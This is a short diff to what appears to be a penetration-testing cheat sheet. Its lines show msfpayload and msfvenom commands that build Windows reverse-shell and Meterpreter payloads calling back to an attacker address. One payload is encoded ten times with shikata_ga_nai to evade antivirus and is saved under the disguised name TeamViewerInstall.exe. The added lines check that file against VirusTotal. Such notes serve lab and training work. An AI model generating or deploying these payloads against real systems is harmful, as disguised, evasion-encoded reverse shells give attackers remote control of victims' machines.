@@ -31,3 +31,8 @@ msfpayload windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 R | msfencode -b
 msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=8080 -e x86/shikata_ga_nai -f exe -i 10 -o /root/Desktop/TeamViewerInstall.exe
 ```
 - This encodes a payload over 10 iterations through `-i 10`
+
+#### Use Virus total to analyze payload
+```bash
+msf-virustotal -k <API key> -f TeamViewerInstall.exe
+```
